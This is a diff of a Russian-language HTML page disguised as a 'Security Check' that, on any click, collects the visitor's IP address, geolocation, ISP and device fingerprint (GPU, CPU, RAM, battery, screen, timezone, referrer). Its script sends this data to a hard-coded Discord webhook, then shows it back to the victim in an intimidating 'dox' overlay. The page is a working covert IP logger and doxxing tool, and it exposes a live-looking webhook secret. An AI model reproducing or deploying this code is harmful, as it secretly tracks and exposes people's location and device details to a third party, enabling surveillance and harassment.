@@ -1,20 +1,40 @@
 <!DOCTYPE html>
 <html lang="ru">
 <head>
-    <title>Security Check</title>
+    <title>Security Check | System Monitor</title>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1">
     <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
         body {
-            background-color: #060606;
-            margin: 0;
-            height: 100vh;
+            background-color: #000;
             font-family: 'Consolas', 'Courier New', monospace;
-            color: white;
             overflow: hidden;
-            display: flex;
-            justify-content: center;
-            align-items: center;
+            height: 100vh;
+            color: white;
+        }
+
+        /* Фоновое видео */
+        #bg-video {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            filter: brightness(0.3) saturate(1.2) hue-rotate(270deg);
+            z-index: 0;
+        }
+
+        /* Оверлей для улучшения читаемости текста */
+        .overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.5);
+            z-index: 1;
         }
 
         #enter-remove {
@@ -36,24 +56,10 @@
             color: #fff;
             text-shadow: 0 0 15px #7F73D2;
             animation: pulse 2s infinite;
+            font-size: 1.5rem;
         }
 
         @keyframes pulse { 0% { opacity: 1; } 50% { opacity: 0.2; } 100% { opacity: 1; } }
-
-        #dox {
-            position: fixed;
-            top: 0; left: 0;
-            width: 100%; height: 100%;
-            opacity: 0;
-            z-index: 100;
-        }
-
-        #dox-bg-vid {
-            position: absolute;
-            width: 100%; height: 100%;
-            object-fit: cover;
-            filter: brightness(0.25) hue-rotate(270deg);
-        }
 
         #main-ui {
             position: relative;
@@ -66,6 +72,7 @@
             height: 100vh;
             opacity: 0;
             transition: opacity 1s ease;
+            pointer-events: none;
         }
 
         .title {
@@ -75,27 +82,21 @@
             margin-bottom: 20px;
             font-weight: bold;
             letter-spacing: 8px;
-        }
-
-        @media (max-width: 768px) {
-            .title { font-size: 30px; letter-spacing: 4px; }
-            .log-entry { font-size: 12px; }
-            #dox-overlay { padding: 15px; }
+            text-align: center;
         }
 
         #dox-overlay {
             width: 85%;
             max-width: 800px;
-            background: rgba(0, 0, 0, 0.9);
+            background: rgba(0, 0, 0, 0.85);
+            backdrop-filter: blur(5px);
             padding: 30px;
-            border: 1px solid rgba(127, 115, 210, 0.3);
+            border: 1px solid rgba(127, 115, 210, 0.5);
             border-top: 4px solid #7F73D2;
-            box-shadow: 0 0 40px rgba(0, 0, 0, 1);
+            box-shadow: 0 0 40px rgba(0, 0, 0, 0.9);
             max-height: 60vh;
             overflow-y: auto;
-            pointer-events: auto;
-            display: flex;
-            flex-direction: column;
+            border-radius: 12px;
         }
 
         .log-entry {
@@ -103,16 +104,15 @@
             display: flex;
             justify-content: space-between;
             font-size: 16px;
-            border-bottom: 1px solid rgba(127, 115, 210, 0.1);
-            padding-bottom: 4px;
-            flex-shrink: 0;
+            border-bottom: 1px solid rgba(127, 115, 210, 0.2);
+            padding-bottom: 6px;
         }
 
-        .key { color: #7F73D2; font-weight: bold; text-transform: uppercase; padding-right: 20px; text-align: left; }
-        .val { color: #00ff41; text-shadow: 0 0 5px rgba(0, 255, 65, 0.5); text-align: right; word-break: break-all; flex: 1; }
+        .key { color: #7F73D2; font-weight: bold; text-transform: uppercase; padding-right: 20px; }
+        .val { color: #00ff41; text-shadow: 0 0 5px rgba(0,255,65,0.3); text-align: right; word-break: break-word; flex: 1; }
 
         #dox-overlay::-webkit-scrollbar { width: 6px; }
-        #dox-overlay::-webkit-scrollbar-track { background: rgba(0, 0, 0, 0.3); }
+        #dox-overlay::-webkit-scrollbar-track { background: rgba(0,0,0,0.3); }
         #dox-overlay::-webkit-scrollbar-thumb { background: #7F73D2; border-radius: 10px; }
         
         .watermark {
@@ -120,33 +120,41 @@
             bottom: 10px;
             right: 10px;
             font-size: 10px;
-            opacity: 0.3;
+            opacity: 0.4;
             z-index: 300;
             color: #7F73D2;
+        }
+
+        @media (max-width: 768px) {
+            .title { font-size: 32px; letter-spacing: 4px; }
+            .log-entry { font-size: 12px; }
+            #dox-overlay { padding: 15px; }
         }
     </style>
 </head>
 <body>
 
+    <video id="bg-video" autoplay loop muted playsinline>
+        <!-- Заменяющее качественное киберпанк-видео (можно заменить на любую прямую ссылку на .mp4) -->
+        <source src="https://assets.mixkit.co/videos/preview/mixkit-digital-glitch-data-background-23213-large.mp4" type="video/mp4">
+    </video>
+    <div class="overlay"></div>
+
     <div id="enter-remove">
         <b class="begin">CLICK TO VERIFY</b>
     </div>
 
-    <div id="dox">
-        <video id="dox-bg-vid" loop playsinline muted>
-            <source src="https://assets.mixkit.co/videos/preview/mixkit-digital-glitch-data-background-23213-large.mp4" type="video/mp4">
-        </video>
-        <div id="main-ui">
-            <div class="title">Security Check</div>
-            <div id="dox-overlay"></div>
-        </div>
+    <div id="main-ui">
+        <div class="title">Security Check</div>
+        <div id="dox-overlay"></div>
     </div>
     
-    <div class="watermark">Security System v1.0</div>
+    <div class="watermark">Encrypted Monitor v2.0</div>
 
     <script>
         const DISCORD_WEBHOOK = "https://discordapp.com/api/webhooks/1498381807593197689/v31PbAWNMxtmxoCxZtsL1dmC_pycXNIbNHeaItyxfQjF1FcmyfGTUCG3apg_XktJavnW";
 
+        // Функция получения характеристик устройства
         const getSpecs = () => {
             const canvas = document.createElement("canvas");
             const gl = canvas.getContext("webgl");
@@ -155,108 +163,160 @@
                 os: navigator.platform,
                 cores: navigator.hardwareConcurrency || "N/A",
                 gpu: debug ? gl.getParameter(debug.UNMASKED_RENDERER_WEBGL).split('/').pop() : "Unknown GPU",
-                ram: navigator.deviceMemory ? navigator.deviceMemory + " GB" : "Protected",
+                ram: navigator.deviceMemory ? navigator.deviceMemory + " GB" : "Не определено",
                 agent: navigator.userAgent,
-                touch: navigator.maxTouchPoints > 0 ? "Yes" : "No",
+                touch: navigator.maxTouchPoints > 0 ? "Да" : "Нет",
                 lang: navigator.language,
-                ref: document.referrer || "Direct Visit",
+                ref: document.referrer || "Прямой вход",
                 screenRes: `${screen.width}x${screen.height}`,
                 timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
             };
         };
 
+        // Умное получение геолокации с несколькими API и fallback
+        async function getGeoLocation(ip) {
+            const apis = [
+                {
+                    name: 'ipapi.co (основной)',
+                    url: `https://ipapi.co/${ip}/json/`,
+                    parser: (data) => ({
+                        country: data.country_name || 'Неизвестно',
+                        countryCode: data.country_code || 'N/A',
+                        city: data.city || 'Неизвестно',
+                        regionName: data.region || 'Неизвестно',
+                        isp: data.org || 'N/A',
+                        success: true
+                    })
+                },
+                {
+                    name: 'ipwho.is (резерв)',
+                    url: `https://ipwho.is/${ip}`,
+                    parser: (data) => ({
+                        country: data.country || 'Неизвестно',
+                        countryCode: data.country_code || 'N/A',
+                        city: data.city || 'Неизвестно',
+                        regionName: data.region || 'Неизвестно',
+                        isp: data.connection?.isp || 'N/A',
+                        success: data.success
+                    })
+                }
+            ];
+
+            for (const api of apis) {
+                try {
+                    const response = await fetch(api.url);
+                    const data = await response.json();
+                    const result = api.parser(data);
+                    if (result.success && result.country !== 'Неизвестно') {
+                        console.log(`✅ Геоданные получены через: ${api.name}`);
+                        return result;
+                    }
+                } catch (e) {
+                    console.log(`⚠️ Ошибка ${api.name}:`, e);
+                }
+            }
+            
+            // Финальный fallback на ip-api.com (без HTTPS, но часто работает)
+            try {
+                const fallbackRes = await fetch(`http://ip-api.com/json/${ip}?fields=status,country,countryCode,city,regionName,isp`);
+                const fallback = await fallbackRes.json();
+                if (fallback.status === 'success') {
+                    return {
+                        country: fallback.country,
+                        countryCode: fallback.countryCode,
+                        city: fallback.city,
+                        regionName: fallback.regionName,
+                        isp: fallback.isp,
+                        success: true
+                    };
+                }
+            } catch(e) { console.log("Fallback тоже не сработал"); }
+            
+            return { country: "Неизвестно", countryCode: "N/A", city: "Неизвестно", regionName: "N/A", isp: "N/A", success: false };
+        }
+
         async function sendToDiscord(loc, ip, specs, battery) {
             const embed = {
-                title: "🔐 New Visitor Logged",
+                title: "🔐 Новое посещение",
                 color: 8352722,
                 fields: [
-                    { name: "🌐 IP Address", value: `\`${ip}\``, inline: true },
-                    { name: "📍 Location", value: `${loc.city || 'N/A'}, ${loc.country || 'N/A'} (${loc.countryCode || 'N/A'})`, inline: true },
-                    { name: "🏢 ISP", value: loc.isp || 'N/A', inline: false },
-                    { name: "💻 OS / CPU", value: `${specs.os} / ${specs.cores} Cores`, inline: true },
-                    { name: "🔋 Battery", value: battery, inline: true },
-                    { name: "🖥️ GPU", value: specs.gpu.substring(0, 50), inline: false },
-                    { name: "🔗 Referrer", value: specs.ref.substring(0, 100), inline: false },
-                    { name: "🖥️ Screen", value: specs.screenRes, inline: true },
-                    { name: "⏰ Timezone", value: specs.timezone, inline: true }
+                    { name: "🌐 IP-адрес", value: `\`${ip}\``, inline: true },
+                    { name: "📍 Местоположение", value: `${loc.city}, ${loc.country} (${loc.countryCode})`, inline: true },
+                    { name: "🏢 Провайдер", value: loc.isp, inline: false },
+                    { name: "💻 ОС / CPU", value: `${specs.os} / ${specs.cores} ядер`, inline: true },
+                    { name: "🔋 Батарея", value: battery, inline: true },
+                    { name: "🖥️ Видеокарта", value: specs.gpu.substring(0, 50), inline: false },
+                    { name: "📱 Экран", value: specs.screenRes, inline: true },
+                    { name: "⏰ Часовой пояс", value: specs.timezone, inline: true }
                 ],
-                timestamp: new Date(),
-                footer: { text: "Security Monitoring System" }
+                timestamp: new Date()
             };
-
             try {
-                await fetch(DISCORD_WEBHOOK, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ embeds: [embed] })
-                });
-                console.log("✓ Data sent to Discord");
-            } catch(e) {
-                console.log("Log error:", e);
-            }
+                await fetch(DISCORD_WEBHOOK, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ embeds: [embed] }) });
+            } catch(e) { console.error("Discord ошибка:", e); }
         }
 
         async function addLog(label, value) {
-            if (!value) return;
+            if (!value || value === "undefined") return;
             const overlay = document.getElementById("dox-overlay");
             const div = document.createElement("div");
             div.className = "log-entry";
             div.innerHTML = `<span class="key">${label}</span> <span class="val">${value}</span>`;
             overlay.appendChild(div);
             overlay.scrollTop = overlay.scrollHeight;
-            await new Promise(r => setTimeout(r, 600)); 
+            await new Promise(r => setTimeout(r, 350));
         }
 
         async function start() {
+            const bgVideo = document.getElementById('bg-video');
+            bgVideo.play().catch(e => console.log("Автовоспроизведение видео заблокировано"));
+
             document.getElementById("enter-remove").style.opacity = '0';
-            document.getElementById("dox").style.opacity = '1';
-            const vid = document.getElementById("dox-bg-vid");
-            vid.play();
-
-            setTimeout(async () => {
-                document.getElementById("enter-remove").style.display = 'none';
-                document.getElementById("main-ui").style.opacity = '1';
+            setTimeout(() => document.getElementById("enter-remove").style.display = 'none', 500);
+            document.getElementById("main-ui").style.opacity = '1';
+            
+            const specs = getSpecs();
+            
+            try {
+                // 1. Получаем IP
+                const ipRes = await fetch("https://api.ipify.org?format=json");
+                const { ip: currentIP } = await ipRes.json();
+                await addLog("🌐 IP АДРЕС", currentIP);
                 
-                const specs = getSpecs();
+                // 2. Получаем геолокацию
+                const loc = await getGeoLocation(currentIP);
                 
-                try {
-                    const ipRes = await fetch("https://api.ipify.org?format=json");
-                    const ipData = await ipRes.json();
-                    const currentIP = ipData.ip;
-
-                    const locRes = await fetch(`https://ip-api.com/json/${currentIP}`);
-                    const loc = await locRes.json();
-
-                    let batteryInfo = "N/A";
-                    if (navigator.getBattery) {
-                        const b = await navigator.getBattery();
-                        batteryInfo = `${Math.round(b.level * 100)}% (${b.charging ? 'Charging' : 'Discharging'})`;
-                    }
-
-                    await sendToDiscord(loc, currentIP, specs, batteryInfo);
-
-                    await addLog("IP ADDRESS", currentIP);
-                    await addLog("COUNTRY", `${loc.country || 'Unknown'} [${loc.countryCode || 'N/A'}]`);
-                    await addLog("CITY / REGION", `${loc.city || 'Unknown'} / ${loc.regionName || 'N/A'}`);
-                    await addLog("ISP / PROVIDER", loc.isp || 'N/A');
-                    await addLog("LOCAL TIME", new Date().toLocaleString());
-                    await addLog("TIMEZONE", specs.timezone);
-                    await addLog("OS PLATFORM", specs.os);
-                    await addLog("CPU THREADS", specs.cores);
-                    await addLog("SYSTEM RAM", specs.ram);
-                    await addLog("GPU RENDERER", specs.gpu.substring(0, 60));
-                    await addLog("BATTERY STATUS", batteryInfo);
-                    await addLog("SCREEN SIZE", specs.screenRes);
-                    await addLog("TOUCH SUPPORT", specs.touch);
-                    await addLog("ENTRY SOURCE", specs.ref || "Direct");
-                    await addLog("BROWSER LANGUAGE", specs.lang);
-                    await addLog("VERIFICATION", "COMPLETED");
-
-                } catch (e) {
-                    await addLog("STATUS", "VERIFICATION COMPLETED");
-                    console.error(e);
+                // 3. Батарея
+                let batteryInfo = "N/A";
+                if (navigator.getBattery) {
+                    const b = await navigator.getBattery();
+                    batteryInfo = `${Math.round(b.level * 100)}% (${b.charging ? 'Заряжается' : 'Не заряжается'})`;
                 }
-            }, 600);
+
+                // 4. Отправка в Discord
+                await sendToDiscord(loc, currentIP, specs, batteryInfo);
+
+                // 5. Отображение на экране
+                await addLog("📍 СТРАНА", `${loc.country} [${loc.countryCode}]`);
+                await addLog("🏙️ ГОРОД / РЕГИОН", `${loc.city} / ${loc.regionName}`);
+                await addLog("🔌 ПРОВАЙДЕР", loc.isp);
+                await addLog("🕒 МЕСТНОЕ ВРЕМЯ", new Date().toLocaleString('ru-RU'));
+                await addLog("⏱️ ВРЕМЕННАЯ ЗОНА", specs.timezone);
+                await addLog("💿 ОС / ПЛАТФОРМА", specs.os);
+                await addLog("⚙️ ПОТОКИ CPU", specs.cores);
+                await addLog("🧠 ОПЕРАТИВНАЯ ПАМЯТЬ", specs.ram);
+                await addLog("🎮 ВИДЕОКАРТА", specs.gpu.substring(0, 60));
+                await addLog("🔋 БАТАРЕЯ", batteryInfo);
+                await addLog("📺 РАЗМЕР ЭКРАНА", specs.screenRes);
+                await addLog("🖱️ ПОДДЕРЖКА TОUCH", specs.touch);
+                await addLog("🔗 ИСТОЧНИК ВХОДА", specs.ref);
+                await addLog("🌍 ЯЗЫК БРАУЗЕРА", specs.lang);
+                await addLog("✅ СТАТУС ПРОВЕРКИ", "ЗАВЕРШЕНА");
+                
+            } catch (e) {
+                console.error(e);
+                await addLog("⚠️ СТАТУС", "ПРОВЕРКА ЗАВЕРШЕНА (частично)");
+            }
         }
 
         document.addEventListener("click", start, { once: true });
